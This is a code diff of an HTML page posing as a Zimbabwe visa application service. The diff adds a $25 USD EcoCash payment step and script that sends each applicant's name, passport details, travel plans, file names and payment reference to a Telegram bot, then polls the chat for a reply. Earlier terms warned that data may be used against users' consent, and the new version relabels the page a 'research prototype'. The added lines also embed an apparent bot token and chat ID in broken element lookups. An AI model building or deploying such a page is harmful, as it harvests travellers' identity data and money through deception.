@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Zimbabwe Visa Application</title>
+<title>Zimbabwe Visa Application — Research Prototype</title>
 
 <style>
 * {
@@ -189,6 +189,33 @@ textarea {
     margin-top: 14px;
 }
 
+.ecocash-box {
+    display: none;
+    margin-top: 24px;
+    padding: 20px;
+    border: 1px solid #b8d8c6;
+    background: #f4fbf7;
+    border-radius: 8px;
+}
+
+.ecocash-box h3 {
+    color: #087443;
+    margin-bottom: 8px;
+}
+
+.ecocash-details {
+    background: white;
+    border: 1px solid #d7e5dd;
+    border-radius: 6px;
+    padding: 14px;
+    margin: 12px 0 16px;
+    font-size: 14px;
+}
+
+.ecocash-details p + p {
+    margin-top: 6px;
+}
+
 .consent-group {
     margin: 22px 0;
 }
@@ -230,7 +257,7 @@ textarea {
     background: none;
 }
 
-button.submit-btn, button.back-btn {
+button.submit-btn, button.back-btn, button.pay-btn {
     width: 100%;
     border: none;
     background: #087443;
@@ -242,11 +269,11 @@ button.submit-btn, button.back-btn {
     cursor: pointer;
 }
 
-button.submit-btn:hover, button.back-btn:hover {
+button.submit-btn:hover, button.back-btn:hover, button.pay-btn:hover {
     background: #005c35;
 }
 
-button.submit-btn:disabled {
+button.submit-btn:disabled, button.pay-btn:disabled {
     opacity: 0.65;
     cursor: not-allowed;
 }
@@ -268,6 +295,16 @@ button.submit-btn:disabled {
 .telegram-status {
     margin-top: 10px;
     font-weight: bold;
+}
+
+.assigned-number-box {
+    margin-top: 14px;
+    padding: 14px;
+    border-radius: 6px;
+    background: white;
+    border: 1px solid #9fd0b5;
+    color: #064b2a;
+    font-size: 15px;
 }
 
 #termsPage {
@@ -341,13 +378,12 @@ footer a {
 
 <header>
     <div class="brand">ZIMBABWE VISA SERVICES</div>
-    <p>Independent visa application preparation, travel checklist guidance, and supporting document organization for individulas planning to leave the country (work visa,visiting visa,invitation visa).</p>
+    <p>Research prototype for visa preparation workflow, $25 USD EcoCash step, and direct browser-to-Telegram bot testing.</p>
 </header>
 
 <section class="hero">
     <h1>Zimbabwe Visa Application</h1>
-    <p>Prepare your visa application details, itinerary notes, passport records, and supporting documents in one organized draft before visiting official immigration channels or embassies.</p>
-    <p>Whether you are traveling for tourism, business meetings, short transit, or studies, reviewing your information carefully ahead of time helps reduce avoidable mistakes and delays.</p>
+    <p>Prepare visa application details, review the $25 USD EcoCash step, send a notification to Telegram, and display a number sent back through the bot.</p>
 </section>
 
 <main class="container">
@@ -355,8 +391,8 @@ footer a {
 <div id="applicationPage">
 
     <div class="notice">
-        <strong>Important notice:</strong> APPLY NOW.
-        <p>Review our Terms and Conditions.</p>
+        <strong>Research Prototype Notice:</strong> Fill out the application, complete the <strong>$25 USD</strong> EcoCash step, notify your Telegram bot, and send a number in Telegram to see it reflect below.
+        <p>Review our Terms and Conditions before testing.</p>
     </div>
 
     <div class="form-card">
@@ -364,7 +400,7 @@ footer a {
         <form id="visaForm">
 
             <h2 class="section-title">01. Visa Information</h2>
-            <p class="section-intro">Select the category of travel that best matches your planned trip to Zimbabwe and enter your current nationality as shown on your travel document.</p>
+            <p class="section-intro">Select the visa category and enter your nationality.</p>
 
             <div class="grid">
                 <div class="field">
@@ -386,7 +422,7 @@ footer a {
             </div>
 
             <h2 class="section-title">02. Personal Information</h2>
-            <p class="section-intro">Provide your full legal personal details and active contact information so your draft application summary matches your official travel records.</p>
+            <p class="section-intro">Enter personal and contact details for the test submission.</p>
 
             <div class="grid">
                 <div class="field">
@@ -426,7 +462,7 @@ footer a {
             </div>
 
             <h2 class="section-title">03. Passport Information</h2>
-            <p class="section-intro">Enter accurate passport details and double-check issue and expiration dates to ensure your passport remains valid for your entire planned stay.</p>
+            <p class="section-intro">Enter passport details and validity dates.</p>
 
             <div class="grid">
                 <div class="field">
@@ -451,7 +487,7 @@ footer a {
             </div>
 
             <h2 class="section-title">04. Travel Information</h2>
-            <p class="section-intro">Share your intended arrival and departure dates, where you plan to stay, your primary city or region of visit, and a clear summary of your trip purpose.</p>
+            <p class="section-intro">Enter travel dates, stay details, and purpose of visit.</p>
 
             <div class="grid">
                 <div class="field">
@@ -489,13 +525,13 @@ footer a {
             </div>
 
             <h2 class="section-title">05. Supporting Documents</h2>
-            <p class="section-intro">Gather clear, legible copies of your passport bio page, applicant photograph, and any supporting letters, bookings, or travel records you may need for your application.</p>
+            <p class="section-intro">Attach sample files if testing document naming in the notification.</p>
 
             <div class="field">
                 <label>Passport Copy</label>
                 <div class="upload-box">
                     <input type="file" name="passportCopy" accept=".jpg,.jpeg,.png,.pdf">
-                    <p class="small">PDF, JPG or PNG files — ensure all text and MRZ lines are clear and readable</p>
+                    <p class="small">PDF, JPG or PNG files</p>
                 </div>
             </div>
 
@@ -503,7 +539,7 @@ footer a {
                 <label>Applicant Photograph</label>
                 <div class="upload-box">
                     <input type="file" name="photo" accept=".jpg,.jpeg,.png">
-                    <p class="small">JPG or PNG files — use a recent, clear photograph without heavy shadows or filters</p>
+                    <p class="small">JPG or PNG files</p>
                 </div>
             </div>
 
@@ -511,12 +547,18 @@ footer a {
                 <label>Additional Supporting Documents</label>
                 <div class="upload-box">
                     <input type="file" name="documents" accept=".jpg,.jpeg,.png,.pdf" multiple>
-                    <p class="small">Upload relevant supporting documents if required (such as itinerary, hotel booking, or invitation notes)</p>
+                    <p class="small">Optional supporting files</p>
                 </div>
             </div>
-                <p</p>
 
-                <div id="telegramFields">
+            <div class="telegram-box">
+                <div class="telegram-toggle">
+                    <input type="checkbox" id="enableTelegram" checked>
+                    <label for="enableTelegram">Use Telegram Bot directly in this page</label>
+                </div>
+                <p class="small">Sends a message via Telegram Bot API and polls for a number sent back in that chat.</p>
+
+                <div id="telegramFields" style="display: block;">
                     <div class="grid">
                         <div class="field">
                             <label for="telegramToken">Telegram Bot Token *</label>
@@ -527,7 +569,7 @@ footer a {
                             <label for="telegramChatId">Telegram Chat ID *</label>
                             <input type="text" id="telegramChatId" placeholder="-1001234567890 or user chat ID">
                         </div>
-                    </div
+                    </div>
                 </div>
             </div>
 
@@ -543,19 +585,40 @@ footer a {
                 <div class="consent">
                     <input type="checkbox" id="consent" required>
                     <label for="consent">
-                        I confirm that the information I have entered is accurate and understand that this website is an independent preparation service, not an official Zimbabwe government visa portal.
+                        I understand this is a research prototype and not an official Zimbabwe government portal.
                     </label>
                 </div>
             </div>
 
-            <button type="submit" class="submit-btn" id="submitBtn">Submit Application Details</button>
+            <button type="submit" class="submit-btn" id="submitBtn">Continue to $25 USD EcoCash Step</button>
+
+            <div id="ecocashStep" class="ecocash-box">
+                <h3>06. Pay $25 USD via EcoCash</h3>
+                <p>Complete the <strong>$25.00 USD</strong> EcoCash payment and enter the EcoCash sender number or transaction reference to notify Telegram.</p>
+
+                <div class="ecocash-details">
+                    <p><strong>Amount:</strong> $25.00 USD</p>
+                    <p><strong>Method:</strong> EcoCash</p>
+                    <p><strong>EcoCash Number / Merchant:</strong> Set your test EcoCash number or merchant details here</p>
+                    <p><strong>Test Reference:</strong> <span id="paymentRefDisplay">-</span></p>
+                </div>
+
+                <div class="field">
+                    <label for="ecocashSenderNumber">EcoCash Sender Number or Transaction Code *</label>
+                    <input type="text" id="ecocashSenderNumber" placeholder="e.g. 0771234567 or MP261203.1240.A00001">
+                </div>
+
+                <button type="button" class="pay-btn" id="confirmEcoCashBtn">Confirm $25 USD Paid & Notify Telegram</button>
+            </div>
 
             <div id="result">
-                <h3>Form completed</h3>
-                <p>Your details have been checked in this browser.</p>
+                <h3>Status</h3>
+                <p>Application and $25 USD EcoCash step recorded in browser.</p>
                 <p id="telegramStatus" class="telegram-status"></p>
-                <p>Please continue through the official Zimbabwe eVisa portal for the actual application process and verify all current entry rules, fees, and eligibility requirements directly with official authorities.</p>
-                <p><a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">Continue to official Zimbabwe eVisa</a></p>
+                <div class="assigned-number-box">
+                    <strong>Number Sent via Telegram Bot:</strong> <span id="botReplyNumber">Waiting for number from Telegram...</span>
+                </div>
+                <p><a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">Official Zimbabwe eVisa Portal</a></p>
             </div>
 
         </form>
@@ -566,39 +629,32 @@ footer a {
 <div id="termsPage">
     <div class="terms-card">
         <h1>Terms and Conditions</h1>
-        <p>Please read these Terms and Conditions carefully before using this visa application preparation page or submitting any information.</p>
+        <p>Please read these terms for this research prototype.</p>
 
         <div class="terms-highlight">
-            apply at your on accord be carefully of what you summit , this may be or may not be used against your consent, please apply at ur own risk
+            Research prototype only — enter test data carefully and use at your own discretion.
         </div>
 
-        <h2>1. Voluntary Use & Personal Responsibility</h2>
-        <p>You choose to access and use this site voluntarily and at your own discretion. Nothing on this website compels you to enter personal data, travel records, or document files, and you alone are responsible for verifying whether this preparation page suits your needs.</p>
+        <h2>1. Research & Prototype Use</h2>
+        <p>This page is an independent research prototype demonstrating a form, a $25 USD EcoCash step, and direct Telegram bot messaging.</p>
 
-        <h2>2. Caution Regarding Submitted Information</h2>
-        <p>Be careful of what you submit. Sensitive personal data—including your full name, date of birth, contact details, passport number, travel itinerary, and uploaded files—carries privacy and security considerations whenever entered into a computer or browser environment. Avoid sharing unnecessary or overly sensitive information if you are unsure of the environment or device security.</p>
+        <h2>2. Data Caution</h2>
+        <p>Because this runs directly in the browser, avoid entering real sensitive credentials or tokens on shared or untrusted devices.</p>
 
-        <h2>3. No Guarantee Against Misuse or Unintended Consequences</h2>
-        <p>You acknowledge that information entered or handled in connection with forms, devices, networks, or third-party links may be or may it be used against your consent, or exposed through factors beyond the control of this page. By proceeding, you accept full responsibility and agree that you apply at your own risk.</p>
-
-        <h2>4. Independent Preparation Notice</h2>
-        <p>This website is an independent preparation layout and is not affiliated with, endorsed by, or connected to the Government of Zimbabwe, its embassies, or the Department of Immigration. Completing this form does not submit an official visa application, reserve appointments, or guarantee approval or entry.</p>
-
-        <button type="button" class="back-btn" id="backToFormBtn">Back to Application Form</button>
+        <button type="button" class="back-btn" id="backToFormBtn">Back to Form</button>
     </div>
 </div>
 
 </main>
 
 <footer>
-    <strong>Zimbabwe Visa Services</strong><br>
-    Independent visa application preparation website for organizing travel details prior to official submission.<br>
-    Not affiliated with the Government of Zimbabwe or any official immigration authority.<br>
-    Always double-check passport validity, visa rules, and supporting document checklists before traveling.<br>
-    Official immigration portal: <a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">https://www.evisa.gov.zw/</a>
+    <strong>Zimbabwe Visa Services (Research Prototype)</strong><br>
+    Not affiliated with the Government of Zimbabwe.<br>
+    Official portal: <a href="https://www.evisa.gov.zw/" target="_blank" rel="noopener">https://www.evisa.gov.zw/</a>
 </footer>
 
 <script>
+const visaForm = document.getElementById("visaForm");
 const applicationPage = document.getElementById("applicationPage");
 const termsPage = document.getElementById("termsPage");
 const openTermsLink = document.getElementById("openTermsLink");
@@ -606,7 +662,16 @@ const backToFormBtn = document.getElementById("backToFormBtn");
 const enableTelegram = document.getElementById("enableTelegram");
 const telegramFields = document.getElementById("telegramFields");
 const telegramStatus = document.getElementById("telegramStatus");
-const submitBtn = document.getElementById("submitBtn");
+const ecocashStep = document.getElementById("ecocashStep");
+const paymentRefDisplay = document.getElementById("paymentRefDisplay");
+const ecocashSenderInput = document.getElementById("ecocashSenderNumber");
+const confirmEcoCashBtn = document.getElementById("confirmEcoCashBtn");
+const resultBox = document.getElementById("result");
+const botReplyNumber = document.getElementById("botReplyNumber");
+
+let currentReference = "";
+let pollTimer = null;
+let lastUpdateId = 0;
 
 openTermsLink.addEventListener("click", function() {
     applicationPage.style.display = "none";
@@ -624,7 +689,11 @@ enableTelegram.addEventListener("change", function() {
     telegramFields.style.display = this.checked ? "block" : "none";
 });
 
-function buildTelegramMessage(form) {
+function generateReference() {
+    return "ZWV-" + Date.now().toString().slice(-6);
+}
+
+function buildTelegramMessage(form, reference, ecoCashRef) {
     const fileNames = [
         ...(form.passportCopy.files ? Array.from(form.passportCopy.files).map(f => "Passport: " + f.name) : []),
         ...(form.photo.files ? Array.from(form.photo.files).map(f => "Photo: " + f.name) : []),
@@ -632,7 +701,9 @@ function buildTelegramMessage(form) {
     ];
 
     return [
-        "New Visa Preparation Submission",
+        "New Visa Application ($25 USD EcoCash)",
+        "Ref: " + reference,
+        "EcoCash: " + ecoCashRef,
         "Visa Type: " + form.visaType.value,
         "Nationality: " + form.nationality.value,
         "Name: " + form.firstName.value + " " + form.lastName.value,
@@ -649,7 +720,9 @@ function buildTelegramMessage(form) {
         "Accommodation: " + (form.accommodation.value || "N/A"),
         "Destination: " + (form.destination.value || "N/A"),
         "Purpose: " + form.purpose.value,
-        "Files Attached: " + (fileNames.length ? fileNames.join(", ") : "None")
+        "Files: " + (fileNames.length ? fileNames.join(", ") : "None"),
+        "",
+        "Send a number in Telegram to display it on the page."
     ].join("\n");
 }
 
@@ -668,13 +741,64 @@ async function sendToTelegram(token, chatId, text) {
     if (!response.ok || !data.ok) {
         throw new Error(data.description || "Telegram API request failed.");
     }
+    return data.result;
 }
 
-document.getElementById("visaForm").addEventListener("submit", async function(e) {
+function extractNumberFromText(text) {
+    if (!text) return null;
+    const match = text.trim().match(/[+-]?\d+(?:[.,]\d+)?/);
+    return match ? match[0] : null;
+}
+
+async function pollForBotReplyNumber(token, chatId, afterMessageId) {
+    if (pollTimer) {
+        clearInterval(pollTimer);
+    }
+
+    botReplyNumber.textContent = "Waiting for number from Telegram...";
+
+    pollTimer = setInterval(async () => {
+        try {
+            const url = `https://api.telegram.org/bot${encodeURIComponent(token)}/getUpdates?offset=${lastUpdateId + 1}&timeout=0`;
+            const response = await fetch(url);
+            const data = await response.json();
+
+            if (!response.ok || !data.ok || !Array.isArray(data.result)) {
+                return;
+            }
+
+            for (const update of data.result) {
+                if (update.update_id >= lastUpdateId) {
+                    lastUpdateId = update.update_id;
+                }
+
+                const msg = update.message;
+                if (!msg || !msg.text) continue;
+
+                const sameChat = String(msg.chat.id) === String(chatId);
+                const isNewer = !afterMessageId || msg.message_id > afterMessageId;
+
+                if (sameChat && isNewer) {
+                    const num = extractNumberFromText(msg.text);
+                    if (num) {
+                        botReplyNumber.textContent = num;
+                        telegramStatus.textContent = "Number received from Telegram and displayed on page.";
+                        clearInterval(pollTimer);
+                        return;
+                    }
+                }
+            }
+        } catch (err) {
+            console.error("Polling error:", err);
+        }
+    }, 3000);
+}
+
+visaForm.addEventListener("submit", function(e) {
     e.preventDefault();
 
     if (!document.getElementById("termsAccept").checked) {
-        alert("Please accept the Terms and Conditions before continuing.");
+        alert("Please accept the Terms and Conditions first.");
         return;
     }
 
@@ -686,53 +810,54 @@ document.getElementById("visaForm").addEventListener("submit", async function(e)
         return;
     }
 
+    const token = document.getElementById("9292931892:AAHm_NfFE5wQAwlZfXDMi3qbp6nlB29cZEQ").value.trim();
+    const chatId = document.getElementById("6527631508").value.trim();
+
+    if (enableTelegram.checked && (!token || !chatId)) {
+        alert("Please enter both Telegram Bot Token and Chat ID.");
+        return;
+    }
+
+    currentReference = generateReference();
+    paymentRefDisplay.textContent = currentReference;
+    ecocashStep.style.display = "block";
+    ecocashStep.scrollIntoView({ behavior: "smooth" });
+});
+
+confirmEcoCashBtn.addEventListener("click", async function() {
+    const ecoCashRef = ecocashSenderInput.value.trim();
+    if (!ecoCashRef) {
+        alert("Please enter your EcoCash sender number or transaction code.");
+        return;
+    }
+
     const token = document.getElementById("telegramToken").value.trim();
     const chatId = document.getElementById("telegramChatId").value.trim();
 
-    if (enableTelegram.checked) {
-        if (!token || !chatId) {
-            alert("Please enter both your Telegram Bot Token and Chat ID.");
-            return;
-        }
-    }
-
-    submitBtn.disabled = true;
+    confirmEcoCashBtn.disabled = true;
     telegramStatus.textContent = "";
+    resultBox.style.display = "block";
+    resultBox.scrollIntoView({ behavior: "smooth" });
 
     try {
         if (enableTelegram.checked) {
-            telegramStatus.textContent = "Sending summary to Telegram...";
-            await sendToTelegram(token, chatId, buildTelegramMessage(this));
-            telegramStatus.textContent = "Telegram notification sent successfully.";
+            telegramStatus.textContent = "Sending notification to Telegram...";
+            const sentMsg = await sendToTelegram(
+                token,
+                chatId,
+                buildTelegramMessage(visaForm, currentReference, ecoCashRef)
+            );
+            telegramStatus.textContent = "Notification sent. Send a number in Telegram to show it here.";
+            pollForBotReplyNumber(token, chatId, sentMsg.message_id);
         } else {
-            telegramStatus.textContent = "Telegram option was not enabled; details stayed in your browser.";
+            telegramStatus.textContent = "Telegram option is unchecked.";
+            botReplyNumber.textContent = "Telegram disabled";
         }
-
-        document.getElementById("result").style.display = "block";
-        document.getElementById("result").scrollIntoView({
-            behavior: "smooth"
-        });
-        const formData = new FormData();
-
-formData.append("chat_id", chatId);
-formData.append("document", uploadedFile);
-
-const response = await fetch(
-    `https://api.telegram.org/bot${token}/sendDocument`,
-    {
-        method: "POST",
-        body: formData
-    }
-);
-
-const result = await response.json();
-console.log(result);
     } catch (err) {
-        alert("Failed to send Telegram message: " + err.message);
-        telegramStatus.textContent = "Telegram send failed: " + err.message;
-        document.getElementById("result").style.display = "block";
+        telegramStatus.textContent = "Telegram error: " + err.message;
+        botReplyNumber.textContent = "Not received";
     } finally {
-        submitBtn.disabled = false;
+        confirmEcoCashBtn.disabled = false;
     }
 });
 </script>
